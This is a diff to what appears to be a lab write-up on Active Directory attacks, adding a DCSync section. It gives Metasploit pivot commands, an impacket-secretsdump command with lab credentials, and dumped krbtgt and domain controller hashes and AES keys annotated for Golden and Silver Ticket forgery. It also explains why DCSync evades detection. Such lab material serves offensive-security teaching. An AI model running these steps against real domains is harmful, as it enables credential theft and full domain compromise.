@@ -194,6 +194,52 @@ svc_backup | HTTP/ws08-backup.ws08.local | trustno1!
 
 # Part 3 - Forged Tickets
 ## DCSync: Domain Keys
+Make sure your meterpreter session is still open:
+```
+sessions
+```
+<img width="784" height="142" alt="{1705021E-8CE9-446E-A8A4-4FBD1B2E9590}" src="https://github.com/user-attachments/assets/af580cf6-2c8d-4ff5-a4dc-124107720599" /><br>
+
+Set up the route:
+```
+sessions -i 1
+run autoroute -s 192.168.77.0/24
+```
+<img width="549" height="139" alt="{9CD69A23-032F-44C3-85A2-984172F6BC61}" src="https://github.com/user-attachments/assets/efbbc192-0c9d-47ca-a008-f62e4d4aee97" /><br>
+
+Run secretdump from another Kali terminal:
+```
+impacket-secretsdump 'ws08.local/svc_backup:trustno1!@192.168.77.53' | tee /tmp/dump.txt
+```
+<img width="837" height="638" alt="{1FC99243-2558-47F7-91E2-82FA2F470749}" src="https://github.com/user-attachments/assets/01934021-0a02-4324-b732-51d948383900" /><br>
+
+Isolate key lines:
+```
+grep -E '^krbtgt|^WS08-DC\$|^svc_backup' /tmp/dump.txt
+```
+<img width="811" height="270" alt="{5FAF8F4A-E41D-4948-8968-562DB2A0562E}" src="https://github.com/user-attachments/assets/7a3d7e6f-46c9-48ab-a9d8-cab9e8777802" /><br>
+Annotated key lines:
+```
+krbtgt:502:aad3b435b51404eeaad3b435b51404ee:194b9b8917e7cbf0cd8dbbaeafd99d5c:::
+└─ RID 502 = krbtgt account. The NT hash (194b9b89...) is the RC4 krbtgt key.
+   This signs all TGTs in the domain → enables Golden Ticket forgery
+
+krbtgt:aes256-cts-hmac-sha1-96:e6c098c63b3bdda30bfc64da76890b37dd10608adc2fb556feb534b921ca2e30
+└─ AES256 form of the krbtgt key. Required for this KDC (RC4 golden tickets rejected).
+
+svc_backup:1107:...:8d7d16aaca4ce189e04f3155e704fafe:::
+└─ NT hash of svc_backup (Domain Admin). 
+
+WS08-DC$:1001:...:14a4790a090a21e905b4cd11967b84dd:::
+└─ DC machine account NT hash. Used to forge Silver Tickets (Task 9)
+   for services running as the DC machine account (e.g. cifs/ws08-dc.ws08.local).
+
+WS08-DC$:aes256-cts-hmac-sha1-96:6aeaff68357aea217ac90d7591c108a0ba45f679b9650fb511718b6674dff2f7
+└─ AES256 form of the DC machine key. Needed for Silver Ticket forgery on this KDC.
+```
+### Why is DCSync traffic hard to detect?
+DCSync is difficult to detect because it abuses a legitimate Active Directory feature rather than exploiting a vulnerability. The MS-DRSR (Directory Replication Service Remote Protocol) is the same protocol domain controllers use to replicate directory changes between each other. When `impacket-secretsdump` runs as `svc_backup`, it sends a valid replication request over the network. No code executes on the DC, no files are written, no services are installed. To a network monitor, the traffic looks identical to routine DC synchronization. The only anomaly is that the source of the replication request is a workstation, not a domain controller. Without specific monitoring for Event ID 4662, this attack is effectively invisible.
+
 ## Golden Ticket
 ## Silver Ticket
 ## Windows-Side Ticket Ops
